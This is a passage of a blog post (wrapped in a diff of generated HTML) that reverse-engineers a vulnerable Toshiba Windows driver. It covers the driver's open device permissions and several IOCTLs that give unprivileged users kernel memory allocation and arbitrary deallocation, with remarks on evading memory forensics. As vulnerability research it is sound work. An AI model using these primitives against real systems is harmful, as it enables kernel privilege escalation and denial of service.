@@ -1,0 +1,1125 @@
+<!DOCTYPE html>
+<html xmlns="http://www.w3.org/1999/xhtml" xml:lang="en-us" lang="en-us">
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    
+
+
+
+
+
+
+
+
+
+
+    
+
+
+
+
+
+
+
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
+
+
+
+
+
+
+    
+    <meta http-equiv="content-type" content="text/html; charset=utf-8">
+
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+    
+    <link rel="icon" href=Fox.png>
+
+    
+    
+
+
+
+
+
+  
+
+
+
+
+
+  
+  
+  
+
+
+<!-- Open Graph image and Twitter Card metadata -->
+
+<title itemprop="name">SlyBits - NCGHBIOSX64.SYS: Analysis of a Vulnerable Windows Driver</title>
+<meta property="og:title" content=SlyBits&#32;-&#32;NCGHBIOSX64.SYS:&#32;Analysis&#32;of&#32;a&#32;Vulnerable&#32;Windows&#32;Driver />
+<meta name="twitter:title" content=SlyBits&#32;-&#32;NCGHBIOSX64.SYS:&#32;Analysis&#32;of&#32;a&#32;Vulnerable&#32;Windows&#32;Driver />
+<meta itemprop="name" content=SlyBits&#32;-&#32;NCGHBIOSX64.SYS:&#32;Analysis&#32;of&#32;a&#32;Vulnerable&#32;Windows&#32;Driver />
+<meta name="application-name" content=SlyBits&#32;-&#32;NCGHBIOSX64.SYS:&#32;Analysis&#32;of&#32;a&#32;Vulnerable&#32;Windows&#32;Driver />
+<meta property="og:site_name" content="My New Hugo Site" />
+
+
+<meta name="description" content="" />
+<meta itemprop="description" content="" />
+<meta property="og:description" content="" />
+<meta name="twitter:description" content="" />
+
+
+<base href="http://localhost:1313/posts/ncghbiosx64-analysis/" />
+<link rel="canonical" href="http://localhost:1313/posts/ncghbiosx64-analysis/" itemprop="url" />
+<meta name="url" content="http://localhost:1313/posts/ncghbiosx64-analysis/" />
+<meta name="twitter:url" content="http://localhost:1313/posts/ncghbiosx64-analysis/" />
+<meta property="og:url" content="http://localhost:1313/posts/ncghbiosx64-analysis/" />
+
+
+<meta property="og:updated_time" content="0001-01-01T00:00:00Z" />
+
+
+<link rel="sitemap" type="application/xml" title="Sitemap" href='http://localhost:1313/sitemap.xml' />
+
+<meta name="robots" content="index,follow" />
+<meta name="googlebot" content="index,follow" />
+
+
+
+  
+    <meta name="twitter:site" content="@slybits101" />
+    <meta name="twitter:creator" content="@slybits101" />
+
+<meta property="fb:admins" content="" />
+
+
+<meta name="apple-mobile-web-app-title" content="My New Hugo Site" />
+<meta name="apple-mobile-web-app-capable" content="yes" />
+<meta name="apple-mobile-web-app-status-bar-style" content="black" />
+
+
+
+
+
+
+<meta name="generator" content="Hugo 0.152.2">
+
+
+    
+    
+
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.607435cac0c3b4b44373c5634a7dd4f3b5b8f756061890d922e60e385c6d551f.css">
+
+
+    
+    <style>
+    body {
+        --sidebar-bg-color: #202020;
+        --sidebar-img-border-color: #515151;
+        --sidebar-p-color: #909090;
+        --sidebar-h1-color: #FFF;
+        --sidebar-a-color: #FFF;
+        --sidebar-socials-color: #FFF;
+        --text-color: #222;
+        --bkg-color: #FAF9F6;
+        --post-title-color: #303030;
+        --list-color: #5A5A5A;
+        --link-color: #268BD2;
+        --date-color: #515151;
+        --table-border-color: #E5E5E5;
+        --table-stripe-color: #F9F9F9;
+        --code-color: #000;
+        --code-background-color: #E5E5E5;
+        --code-block-color: #FFF;
+        --code-block-background-color: #272822;
+        --moon-sun-color: #FFF;
+        --moon-sun-background-color: #515151;
+    }
+    body.dark-theme {
+        --text-color: #EEE;
+        --bkg-color: #121212;
+        --post-title-color: #DBE2E9;
+        --list-color: #9D9D9D;
+        --link-color: #268BD2;
+        --date-color: #9A9A9A;
+        --table-border-color: #515151;
+        --table-stripe-color: #202020;
+        --code-color: #FFF;
+        --code-background-color: #515151;
+        --code-block-color: #FFF;
+        --code-block-background-color: #272822;
+    }
+    body {
+        background-color: var(--bkg-color);
+    }
+</style>
+
+</head>
+
+    <body class="">
+        <div class="wrapper">
+            <aside class="sidebar">
+    <div class="container sidebar-sticky">
+        <div class="light-dark" align="right">
+    <button class="btn-light-dark" title="Toggle light/dark mode">
+        <svg class="moon" xmlns="http://www.w3.org/2000/svg" width="1em" height="1em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M6 .278a.768.768 0 0 1 .08.858a7.208 7.208 0 0 0-.878 3.46c0 4.021 3.278 7.277 7.318 7.277c.527 0 1.04-.055 1.533-.16a.787.787 0 0 1 .81.316a.733.733 0 0 1-.031.893A8.349 8.349 0 0 1 8.344 16C3.734 16 0 12.286 0 7.71C0 4.266 2.114 1.312 5.124.06A.752.752 0 0 1 6 .278z"/>
+        </svg>
+        <svg class="sun" xmlns="http://www.w3.org/2000/svg" width="1em" height="1em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M8 12a4 4 0 1 0 0-8a4 4 0 0 0 0 8zM8 0a.5.5 0 0 1 .5.5v2a.5.5 0 0 1-1 0v-2A.5.5 0 0 1 8 0zm0 13a.5.5 0 0 1 .5.5v2a.5.5 0 0 1-1 0v-2A.5.5 0 0 1 8 13zm8-5a.5.5 0 0 1-.5.5h-2a.5.5 0 0 1 0-1h2a.5.5 0 0 1 .5.5zM3 8a.5.5 0 0 1-.5.5h-2a.5.5 0 0 1 0-1h2A.5.5 0 0 1 3 8zm10.657-5.657a.5.5 0 0 1 0 .707l-1.414 1.415a.5.5 0 1 1-.707-.708l1.414-1.414a.5.5 0 0 1 .707 0zm-9.193 9.193a.5.5 0 0 1 0 .707L3.05 13.657a.5.5 0 0 1-.707-.707l1.414-1.414a.5.5 0 0 1 .707 0zm9.193 2.121a.5.5 0 0 1-.707 0l-1.414-1.414a.5.5 0 0 1 .707-.707l1.414 1.414a.5.5 0 0 1 0 .707zM4.464 4.465a.5.5 0 0 1-.707 0L2.343 3.05a.5.5 0 1 1 .707-.707l1.414 1.414a.5.5 0 0 1 0 .708z"/>
+        </svg>
+    </button>
+</div>
+
+        <div class="sidebar-about">
+    <h1 class="brand">
+        
+            <a href="http://localhost:1313/">
+                <img src="/images/slybits.png" alt="brand image">
+            </a>
+        
+        
+            <a href="http://localhost:1313/">
+                <h1>SlyBits</h1>
+            </a>
+        
+    </h1>
+    <p class="lead">
+    Low-level Tinkering
+    </p>
+</div>
+
+        <nav>
+    <ul class="sidebar-nav">
+		
+			
+				
+					<li><a href="/">Home</a></li>
+				
+			
+		
+			
+		
+
+	
+        
+        
+        
+        
+            
+
+            
+                
+                
+            
+            
+                
+                
+                        
+                
+            
+                
+                
+            
+        
+        
+            
+
+            
+                
+                
+                    <li class="heading">
+                        <a href="/posts/">Posts</a>
+                    </li>
+                    
+                        <li class="sub-heading">
+                            Recent
+                        </li>
+                        
+                            <li class="bullet">
+                                <a href="http://localhost:1313/posts/ncghbiosx64-analysis/">NCGHBIOSX64.SYS: Analysis of a Vulnerable Windows Driver</a>
+                            </li>
+                        
+                            <li class="bullet">
+                                <a href="http://localhost:1313/posts/win-kernel-debug-on-mac/">Windows Kernel Debugging on a MacBook</a>
+                            </li>
+                        
+                            <li class="bullet">
+                                <a href="http://localhost:1313/posts/x64-keylogger-shellcode/">x64 Shellcode: A Rudimentary Keylogger</a>
+                            </li>
+                        
+                    
+                
+            
+            
+                
+                
+                        
+                
+            
+                
+                
+            
+        
+
+    </ul>
+</nav>
+
+        
+
+
+    <a target="_blank" class="social" title="LinkedIn" href="https://linkedin.com/in/kareem-rufai">
+        <svg xmlns="http://www.w3.org/2000/svg" width="1em" height="1.2em" viewBox="0 0 448 512">
+            <path fill="currentColor" d="M416 32H31.9C14.3 32 0 46.5 0 64.3v383.4C0 465.5 14.3 480 31.9 480H416c17.6 0 32-14.5 32-32.3V64.3c0-17.8-14.4-32.3-32-32.3zM135.4 416H69V202.2h66.5V416zm-33.2-243c-21.3 0-38.5-17.3-38.5-38.5S80.9 96 102.2 96c21.2 0 38.5 17.3 38.5 38.5c0 21.3-17.2 38.5-38.5 38.5zm282.1 243h-66.4V312c0-24.8-.5-56.7-34.5-56.7c-34.6 0-39.9 27-39.9 54.9V416h-66.4V202.2h63.7v29.2h.9c8.9-16.8 30.6-34.5 62.9-34.5c67.2 0 79.7 44.3 79.7 101.9V416z"/>
+        </svg>
+    </a>
+
+
+    <a target="_blank" class="social" title="Twitter" href="https://twitter.com/slybits101">
+        <svg xmlns="http://www.w3.org/2000/svg" width="1.2em" height="1.2em" viewBox="0 0 16 16">
+            <path fill="currentColor" d="M5.032 14.286c6.037 0 9.34-4.837 9.34-9.032c0-.137 0-.274-.01-.41A6.56 6.56 0 0 0 16 3.2c-.6.256-1.235.425-1.885.5a3.207 3.207 0 0 0 1.443-1.757c-.645.37-1.35.63-2.085.77a3.322 3.322 0 0 0-1.862-.958a3.384 3.384 0 0 0-2.082.334a3.223 3.223 0 0 0-1.442 1.49a3.08 3.08 0 0 0-.208 2.03a9.57 9.57 0 0 1-3.747-.963a9.269 9.269 0 0 1-3.018-2.354a3.086 3.086 0 0 0-.36 2.314c.189.787.68 1.475 1.376 1.924a3.344 3.344 0 0 1-1.49-.398v.04c0 .734.263 1.444.743 2.01a3.3 3.3 0 0 0 1.89 1.102c-.483.128-.99.146-1.482.055a3.19 3.19 0 0 0 1.168 1.577a3.36 3.36 0 0 0 1.9.627A6.732 6.732 0 0 1 0 12.86a9.527 9.527 0 0 0 5.032 1.423"/>
+        </svg>
+    </a>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+    <a target="_blank" class="social" title="Email" href="mailto://slybits@outlook.com">
+       <svg xmlns="http://www.w3.org/2000/svg" width="1em" height="1.2em" viewBox="0 0 485.211 485.211">
+            <path fill="currentColor" d="M301.393,241.631L464.866,424.56H20.332l163.474-182.928l58.801,51.443L301.393,241.631z M462.174,60.651H23.027 l219.579,192.142L462.174,60.651z M324.225,221.67l160.986,180.151V80.792L324.225,221.67z M0,80.792v321.029L160.972,221.64 L0,80.792z"/>
+       </svg>
+    </a>
+
+
+
+
+        <p class="footnote">
+    <br>
+    &copy; 2026 SlyBits. All rights reserved.
+</p>
+
+  </div>
+</aside>
+
+            <main class="content container">
+                <div class="post">
+  <div class="info">
+  <h1 class="post-title">
+    <a href="http://localhost:1313/posts/ncghbiosx64-analysis/">NCGHBIOSX64.SYS: Analysis of a Vulnerable Windows Driver</a>
+  </h1>
+
+  <div class="headline">
+    <div>
+      
+      
+      <span> - </span>
+      <span class="reading-time">
+        
+          
+        
+
+        <span>34 mins read</span>
+      </span>
+    </div>
+
+    
+  </div>
+
+  
+  
+
+  
+</div>
+
+  <p><img src="images/klog.png" alt="Klog"></p>
+<p>  </p>
+<h2 id="prologue">Prologue</h2>
+<p>Decades ago, a time when NOKIA was the giant of the mobile phone industry and UBER wasn’t even a thing yet, I was a proud owner of a Toshiba Satellite R15. (<em>Yup, I’m that old</em>). With its iconic 180˚ swivel hinge and digital pen, it was a beauty to behold and I was quick to convert it into a tablet in public spaces….you know, for show off.
+Anyways, now that I am into vulnerability research on Windows drivers, I figured I’d go for Toshiba drivers, if anything to reconcile myself to all the exposures I had back then when I was feeling fly.</p>
+<p>Please note that NCGHBIOSX64.SYS; the analyzed driver in this post isn’t a novel find, it is already on <a href="https://www.loldrivers.io" target="_blank">loldrivers.io</a> likely because of a dangerous function (MmMapIoSpace) in its IAT. However, I wasn’t privy to this at the time I was culling drivers from Toshiba’s website for analysis. Nonetheless, this is nothing to worry about as this writeup is focused on other powerful cap-abilities other than MmMapIoSpace. In fact, that right there, is the last you’ll ever see the function mentioned in this post. So saddle up Sebastian, we’ve got bigger fish to fry.</p>
+<p>Windows drivers come in different models: WDM, KMDF, NDIS, MiniFilter FS, etc. The driver analyzed here is based on WDM, and arguably the best introductory resource out there on this type of driver is <a href="https://alice.climent.red/posts/process-killer-driver/" target="_blank">this blogpost</a> by Madame Alice. I recommend that you read it as it does a good job explaining some concepts better than I ever could, and there might be some things that you’ll see on here that will probably resonate more only after reading her post. So again, I recommend you read it.</p>
+<p>For reference purposes, the OS used for this writeup is Windows 11, and the kernel structure resource used is Vergillius Project. Without further ado, let’s get this party started.
+  
+  </p>
+<h2 id="preliminaries">Preliminaries</h2>
+<p>A preliminary step in analyzing a given driver is to of course drop it into a disassembler and then load it into a test environment. For the first part, simply launch and point your preferred SRE tool (Ghidra, IDA, etc.) at it, and for the latter, use <strong>sc.exe</strong></p>
+<p><code>sc create NCHGBIOS2x64 type= kernel start= auto binPath= &quot;C:\Drivers\NCHGBIOS2x64.sys&quot;</code></p>
+<p>You can also use the OSR Driver Loader tool from Open Systems Resources, as in the numbered image below.</p>
+<!-- raw HTML omitted -->
+<p>When completely done with the research, you may remove the driver from the system by clicking <strong>Stop Service</strong> and <strong>Unregister Service</strong>
+  </p>
+<p>  </p>
+<h2 id="accessible-interfaces-and-permissions">Accessible Interfaces and Permissions</h2>
+<p>For a given driver, two important things to check are:</p>
+<ul>
+<li>If the driver exposes any interface to user space.</li>
+<li>The access permissions on the exposed interface</li>
+</ul>
+<p>The benefit of the first to us, is the ease of interacting and potentially manipulating kernel-level code flow as a logged-on user. The check for this can be done in the disassembler by looking at the Import Address Table (IAT) for certain functions with terms or keywords along the lines of Create(Interface/Port/Device). For any candidates found, simply look its purpose up on MSDN to ascertain that it does expose interfaces for user interaction. In the case of this driver, our function is <strong>IoCreateDevice</strong> and the exposed interface is <strong>\Device\nchgbios2.</strong></p>
+<p>As for the access permission, its use to us is to determine which user is allowed to communicate with the driver through this interface. An easy way to check for this is by using another tool by OSR called DeviceTree. Below is an image with numbered steps for checking the interface permissions. As depicted in the image, <strong>Everyone</strong> is allowed <strong>All Access</strong> (<em>Full Access/Permissions</em>) to the exposed device interface. This, in my opinion, <em><strong>IS</strong></em> the vulnerability associated with this driver; <em><strong>Lack of Access Control.</strong></em>
+Anyways, what it all means in essence is that, we don’t need to have Admin access to exploit this driver, if found in a client’s environment during an engagement….<em>Awesome!</em></p>
+<!-- raw HTML omitted -->
+<p>  </p>
+<h2 id="dispatch-handler">Dispatch Handler</h2>
+<p>From the exposed device interface, we can infer that this driver is designed to receive input for processing, and as such, there should be some dedicated function or routine to handle this processing….that function is known as the Dispatch Handler or Dispatch Routine.
+To identify our desired dispatch routine we first have to consult the MajorFunction array, which begins at offset 0x70 into the DRIVER_OBJECT structure on 64bits drivers.
+<em>Below is an image from Vergilius Project for quick reference.</em>
+<!-- raw HTML omitted --></p>
+<p>Each entry within the MajorFunction array is 8bytes wide and its actual position or offset within the DRIVER_OBJECT structure can be calculated with the formula: <strong>Offset = 0x70 + (MajorFunctionCode x 8)</strong>; <em>where</em> <em><strong>MajorFunctionCode</strong></em> <em>is a hex number that runs from 0 to 0x1b</em>.
+Each MajorFunctionCode or number represents a unique operation that a driver can perform, provided it has pre-registered a dedicated function or routine for that given operation during initialization.
+Here below is a snipped image showing a one-to-one matching of some IRP code to their respective operation.</p>
+<p>Now, in this instance, what we want is the IRP_MJ_DEVICE_CONTROL MajorFunctionCode which maps to <strong>0xe</strong>. This array entry usually points to custom functionality code within the driver, which can typically be accessed with the <strong>DeviceIoControl</strong> API along with specific IOCTL code.
+Using the formula from above, our equation would be: <strong>0x70 + (0xe x 8)</strong>, resulting in <strong>0xE0</strong>, and that is the actual position of IRP_MJ_DEVICE_CONTROL within the DRIVER_OBJECT structure.
+So, armed with this knowledge, our dispatch handler would be the function placed into offset 0xE0 in the DriverObject. Here in our disassembly, it is represented as <strong>[RDI+E0]</strong>, and the associated Dispatch Handler is <strong>sub_110F8</strong>.<br>
+ </p>
+<p> </p>
+<h2 id="sub_110f8">SUB_110F8</h2>
+<p>Walking this subroutine from the top, it is clear that it has only two arguments. Considering the subroutine is referenced by a MajorFunction entry, let’s take a quick peek at the last line of the Vergillius image from above. Right in there we can see that the arguments associated with the MajorFunction array entry are two as well: <strong>Device Object</strong> and <strong>IRP</strong>. These are the arguments that have been propagated to our dispatch handler <em><strong>sub_110f8</strong></em>. Following the MASM x64 ABI convention, Device Object would be in RCX and IRP in RDX.<br>
+<strong>Note:</strong> You can think of IRP as a box (or structure) that contains all the necessary information associated with a particular operation that a driver is requested to perform.
+<!-- raw HTML omitted -->
+<em><strong>Lines 1 - 11:</strong></em> the first 11 lines of instructions in the subroutine can be considered as part of the function prologue and so we will skip over it</p>
+<p><em><strong>Line 12:</strong></em> here the data residing at offset 0xB8 of RDX (IRP) is copied into RAX. Consulting Vergillius Project, the data at this offset (matching our anticipated I/O operation) is called <strong>CurrentStackLocation</strong>. It is a stack entry structure that contains the operation code and parameters that a driver needs to process the IRP sent to it.</p>
+<p><em><strong>Lines 13 &amp; 14:</strong></em>
+IRP, currently in RDX, is saved into RBP.
+Then, some data at offset 8 into RAX (CurrentStackLocation) is accessed and stored into EDX. Checking with our handy friend Vergillius, we find that this data is the <strong>OutputBufferLength</strong>, in particular the one associated with DeviceIoControl, as that is our user-mode API call that will let us access or reach this section of the driver’s code.
+For reference, OutputBufferLength is the size of the OutputBuffer that will contain the result of the operation requested of the driver.</p>
+<p><em><strong>Lines 15 - 17:</strong></em>
+IRP (now also in RBP) is accessed at offset 0x38 and the value stored at that location is nulled out. Looking at Vergillius, we see that there is no direct offset 0x38 in the listing. However there is a browsable struct at offset 0x30 called <strong>IoStatus</strong>. Clicking on its type (<em><strong>_IO_STATUS_BLOCK</strong></em>) leads to its members page, and right there at offset 0x8 is a member called <strong>Information</strong>, which is actually what’s being nulled out in the disassembly.
+Here, <strong>Information</strong> is a member of the IoStatus structure within which a byte amount is stored at the completion of a routine or operation. The size of this byte is then used by the I/O Manager to determine the amount of data to be copied from the SystemBuffer back to the user, as output. So what we see in the disassembly can be thought of as a preemptive reset of the value residing at that location.</p>
+<p>Next, in line 16, RAX which holds <strong>CurrentStackLocation</strong> is accessed at offset 0x18 and the 32bits value in that location is copied into ECX. Again, given that the path that would ideally lead to this section of code would be via <strong>DeviceIoControl</strong> API, then the struct to focus on when consulting the CurrentStackLocation page on Vergillius is the DeviceIoControl struct.
+Now offset 0x18 into it is the <strong>IoControlCode</strong> <em>aka</em> IOCTL code.
+IOCTL code is a 32bits value that encodes within it, different fields like Device Type, Buffer Transfer Method, Access Type and Function Index as bits.
+As an example, the last bit of an IOCTL represents its Buffer Transfer Method, so performing an <strong>AND 3</strong> operation on the last bit of 0x22A000 produces zero, which maps to METHOD_BUFFERED; a data transfer method where Input and Output are written to the same system buffer. Decoding IOCTL codes always reveal interesting and useful information about a driver’s inner workings.</p>
+<p>Finally, on line 17, offset 0x18 into RBP (<strong>IRP</strong>) is accessed and the data within is copied into RSI. Consulting Vergie, the value here is <strong>SystemBuffer</strong>, which at this stage of the code flow would contain a copy of user Input.<br>
+<strong>Note:</strong> <em>This value could also be either</em> <em><strong>MasterIrp</strong></em> <em>or</em> <em><strong>IrpCount</strong></em> <em>in certain cases. The only way to confidently determine which it is context; by looking at the surrounding code and observing how the value in the register (RSI in this case) is subsequently used</em>.<br>
+<em>In my case, I made a guess from the next line of code which contains an IOCTL code that has a METHOD_BUFFERED transfer method encoded in it</em>.<br>
+ </p>
+<p> </p>
+<h2 id="a-quick-word-on-ioctl-code">A QUICK WORD ON IOCTL CODE</h2>
+<p>IOCTL codes are special 32bits numeric identifiers that are used to communicate a desired operation for a driver to perform. These numeric identifiers are unique to each driver and they encode within them specific information associated with the particular operation to perform. In disassembly, you would often see evaluation instructions like <strong>CMP</strong>, <strong>SUB</strong> used on the IOCTL codes sent to a driver, followed by conditional branch instructions like <strong>JZ</strong>, <strong>JNZ</strong> etc. to transfer execution control to the dedicated function created for that particular operation. Worth pointing out is that the IOCTL code sent to a driver must match the right IOCTL within the driver, else the driver would do nothing or worse perform a totally different operation than was intended by the requestor. IOCTL codes are the gateways to a driver’s inner functionality, so for us reverse engineering noobs, identifying the actual one that leads to our much desired code path is very important.</p>
+<p>There are 4 user data transfer methods associated with IOCTLs. Depending on the IOCTL request, the I/O manager would select the appropriate one to use for passing the user buffers associated with the request, over to the driver. These methods are usually encoded in the IOCTL code itself and can be decoded with <em><strong>&lt; IOCTL Code &gt; &amp; 3</strong></em>.</p>
+<table>
+  <thead>
+      <tr>
+          <th>Method</th>
+          <th>Input</th>
+          <th>Output</th>
+          <th>Driver receives</th>
+          <th>Often Used</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>METHOD_BUFFERED (0)</td>
+          <td>Copied</td>
+          <td>Copied</td>
+          <td>Irp-&gt; AssociatedIrp.SystemBuffer</td>
+          <td>When very little data is involved</td>
+      </tr>
+      <tr>
+          <td>METHOD_IN_DIRECT (1)</td>
+          <td>Copied</td>
+          <td>Mapped (MDL)</td>
+          <td>SystemBuffer + Irp-&gt; MdlAddress</td>
+          <td>In Write Operations</td>
+      </tr>
+      <tr>
+          <td>METHOD_OUT_DIRECT (2)</td>
+          <td>Copied</td>
+          <td>Mapped (MDL)</td>
+          <td>SystemBuffer + Irp-&gt; MdlAddress</td>
+          <td>In Read Operations</td>
+      </tr>
+      <tr>
+          <td>METHOD_NEITHER (3)</td>
+          <td>Not copied</td>
+          <td>Not copied</td>
+          <td>Raw user pointers</td>
+          <td>NOT RECOMMENDED; ☠️ risky</td>
+      </tr>
+  </tbody>
+</table>
+<p>For the sake of this article, we will be looking at just 4 IOCTL codes, although there are more IOCTL codes offering interesting and powerful kernel-level abilities within the driver.</p>
+<h3 id="anchor-point">ANCHOR POINT</h3>
+<p>Our IOCTL code journey begins at offset 0x1113C, where the IOCTL value 22A00h is moved into EAX. Next it is compared against the value in ECX which (<em>from previous analysis above</em>) contains the IOCTL code passed in by the requestor. The outcome of this comparison determines the direction of code flow from these 3 possible paths below:</p>
+<ul>
+<li>If the IOCTL value passed in is greater than 22A000h, execution jumps to offset 0x1141C</li>
+<li>If the IOCTL value passed in matches 22A000h, execution jumps to offset 0x113BB</li>
+<li>If the IOCTL value passed in is lesser than 22A000h, execution simply continues at offset 0x1114F</li>
+</ul>
+<p>This <em><strong>check and route process</strong></em> is what every IOCTL code that comes in to the driver will go through, and as such this section will be our base of reference point for the rest of the article involving IOCTL values. To this effect, we will call it <strong>Anchor Point</strong>.<br>
+ </p>
+<p> </p>
+<h2 id="ioctl-0x22a000">IOCTL 0x22A000</h2>
+<p><strong>IOCTL Method Precheck:</strong> <em><strong>0x22A000 &amp; 3 = 0</strong></em>, <em>meaning METHOD_BUFFERED; which is commonly used when there is little to no data to copy from and back to userland. With this method, Input and Output (if any) both share a single allocated kernel buffer</em>.</p>
+<h3 id="analysis">Analysis:</h3>
+<p>Using the directive from the Anchor Point, IOCTL 0x22A000 matches the second condition, so we’ll simply start off our analysis at <em>loc_113BB</em>.<br>
+Here we see EDX compared against 0x10. EDX at this point holds the <em><strong>OutputBufferLength</strong></em> (<em>From Lines 13 - 14 of sub_110F8 analysis above</em>).<br>
+If <em><strong>OutputBufferLength</strong></em> is lesser than 0x10, execution goes to <em>loc_113C0</em>, where C000009Ah is placed into EDI, and then the code flows to <em>loc_11647</em> which executes <strong>IofCompleteRequest</strong>; an API that is called when the driver is done with servicing a request. In essence, nothing of benefit happens on this path, and looking up C000009Ah online reveals why. It is an NT Status code for <strong>STATUS_INSUFFICIENT_RESOURCES</strong>, which totally makes sense because the branch that leads down this way is only followed if OutputBufferLength is lesser than 0x10, hence insufficient for the requested operation. The takeaway here is that the size of our output buffer must not be lesser than 0x10.</p>
+<!-- raw HTML omitted -->
+<p>The alternative branch will take us to <em>loc_113CA</em> (<em><strong>JNB loc_113CA</strong></em>), if <em><strong>OutputBufferLength</strong></em> is NOT lesser than 0x10. At this location, the lower 32bits contents of RSI (<em><strong>SystemBuffer</strong></em>; <em>which holds a copy of user’s input</em>) is moved into EAX, then bit-shifted in the left direction 12 times. So if the user input was 0x1, then it will become 0x1000 after the 12 left bit-shift. Afterwards, the bit-shifted value is passed as the <em>NumberOfBytes</em> parameter in a call to <strong>MmAllocateContiguousMemory</strong> API, which will allocate a contiguous memory in the amount of the bit-shifted value and then return a kernel-space address pointing to this allocation.<br>
+If this memory allocation succeeds, it is initialized to nulls by the <strong>Memset</strong> routine, and then passed to <strong>MmGetPhysicalAddress</strong> to obtain the actual physical address associated with the just allocated contiguous memory.</p>
+<p>Next, the kernel-space address (RBX) and the physical address (RCX) are both moved into offsets of RSI (<em><strong>SystemBuffer</strong></em>) as output. Then the value 0x10 is moved into RBP+38, which from earlier analysis (<em>Lines 15 - 17 of Sub_110F8</em>) is <em><strong>Information</strong></em>; a value that is used by the I/O Manager to determine the amount of data to be copied from the <em><strong>SystemBuffer</strong></em> back to the user.<br>
+Finally, an unconditional jump is made to <em>loc_11645</em> which eventually leads to <strong>IofCompleteRequest</strong> signaling the successful completion of the IRP request sent to the driver.<br>
+The takeaway here is that this IOCTL 0x22A000 with the right arguments, will make the driver allocate memory and then return both the kernel-space and physical address pointers of this memory to us.</p>
+<p>To test this analysis theory, below is a snippet from a mashed up C code that sends the IOCTL to the driver along with the parameter needed as discovered during analysis. From observation, I have found that when sending input to drivers, it is best to define and use <em><strong>structs</strong></em> to supply the input values. Another thing worth noting close to the end of the image is that <strong>0x1</strong> is written to the <strong>vale member</strong> of the <strong>ME_BUFFER</strong> struct. This value is what the driver will bit shift 12 times to the left. As a result, 0x1 will become 0x1000, and will be used for the size of the memory to be allocated. The <strong>pad</strong> member is just for padding to have enough space for the output, since this is for testing.
+<!-- raw HTML omitted --></p>
+<p>Compiling and running the code returns memory addresses as hoped. Checking Page table information on this memory address shows we have a non-paged, writeable and executable kernel memory allocation on our hands…..Fun Times AHOY!!!
+<!-- raw HTML omitted --></p>
+<p><em><strong>IOCTL 0x22A000 = Kernel Memory Allocation</strong></em><br>
+ </p>
+<p> </p>
+<h2 id="ioctl-0x22a004">IOCTL 0x22A004</h2>
+<p><strong>IOCTL Method Precheck:</strong> <em><strong>0x22A004 &amp; 3 = 0</strong></em>, <em>meaning METHOD_BUFFERED; which is commonly used when there is little to no data to copy from and back to userland. With this method, Input and Output (if any) both share a single allocated kernel buffer</em>.</p>
+<h3 id="analysis-1">Analysis:</h3>
+<p>Referencing our anchor point, we will begin our analysis at <em>loc_1141C</em> because this IOCTL is greater than 22A000h.<br>
+Here the value 22A004h is subtracted from ECX (<em>the IOCTL code sent in to driver</em>), and if the result equals zero, execution will jump to <em><strong>loc_11637</strong></em>, (<em>we will follow this jump because this particular IOCTL being analyzed will match the condition</em>).<br>
+At <em>loc_11637</em> the value in RSI (<em><strong>SystemBuffer</strong></em> - <em>our input value</em>) is moved into RCX and a sanity check is performed on it to ensure that it isn’t null, because if it is NULL, execution will go to <em>loc_11645</em> which leads to <strong>IofCompleteRequest</strong> signaling the driver is done honoring the request.</p>
+<!-- raw HTML omitted -->
+<p>Now if it isn’t null, the function <strong>MmFreeContiguousMemory</strong> is called using our input (<em>already in RCX</em>) as parameter. From the name of this function and with MSDN documentation, we can easily tell that the expected input here is a memory address, most likely, the one allocated by the previous IOCTL from above. Thereafter, execution will flow to <em>loc_11645</em> and then to <strong>IofCompleteRequest</strong> wrapping up this request.
+So this IOCTL will do the opposite of what the previous one does; meaning with it, we have the ability to clean up any memory allocated during exploitation, to avoid the shrewd lens of memory forensics.</p>
+<p><em><strong>IOCTL 0x22A004 = Arbitrary Memory Deallocation</strong></em></p>
+<p>Now, I have put Arbitrary in this IOCTL tag simply because from its logic, it’s clear it will deallocate any memory passed to it. Using this we can cause a DOS (<em>or even privilege escalation depending on the circumstances</em>) by deallocating memory from another process or maybe even combining it with the IOCTL above to trigger and exploit a manufactured Use-After-Free.
+Some fun times it would be…..if only we had the mechanism or primitive to read and obtain a valid pointer, to begin with.</p>
+<p> </p>
+<p> </p>
+<h2 id="ioctl-0x22604e">IOCTL 0x22604E</h2>
+<p><strong>IOCTL Method Precheck:</strong> <em><strong>0x22604E &amp; 3 = 2</strong></em>, <em>meaning METHOD_OUT_DIRECT; which is commonly used when the driver will read and return data to user land.</em></p>
+<h3 id="analysis-2">Analysis:</h3>
+<p>With a clear direction from our Anchor Point, we will begin analysis at <em>0x1114F</em>, as this IOCTL value is lesser than 22A000h.<br>
+Here we see 226020h subtracted from the IOCTL sent in, if the remainder value in ECX is zero it will jump (<strong>JZ</strong>) to <em>loc_113A0</em>, if not zero then it proceeds to subtract other values from ECX and directing execution to different locations depending on the outcome of the <strong>SUB</strong> operation. In order to speed things up, we’ll keep following the red arrow branches (<em>Graph View</em>) until the very last instruction in this section involving operations on our IOCTL value along with a jump that’s dependent on the Zero Flag (<strong>JZ</strong>, <strong>JNZ</strong>). We’ll also cumulatively add each of the value seen subtracted from or evaluated against ECX.<br>
+This will bring us to <em>loc_11184</em> which contains the instruction <strong>cmp ecx, 8</strong>. Also the total of the hex values subtracted from ECX is (226020+4+4+4+14+6+8) = 22604Eh.<br>
+Of course another way to identify the right IOCTL value that leads to a desired code path is to first identify the desired location, and then backtrace the flow of IOCTL that trickles into it…..<em>potato, potahto!</em></p>
+<p>Moving on, at <em>loc_11184</em> we see a comparison of the value in ECX with 8, and the conditional jump (<em>JNZ</em>) following it will direct the code flow to <em>loc_11456</em> if the outcome of the comparison is not zero. The code at that location places 0xC0000002 (NT status code for NOT_IMPLEMENTED) into EDI, jumps to <em>loc_11647</em> which eventually leads to <strong>IofCompleteRequest</strong>; definitely not our ideal path.</p>
+<p>However, if the outcome of the comparison results in a zero, the Zero Flag will be set and execution will move to <em>loc_1118D</em>.<br>
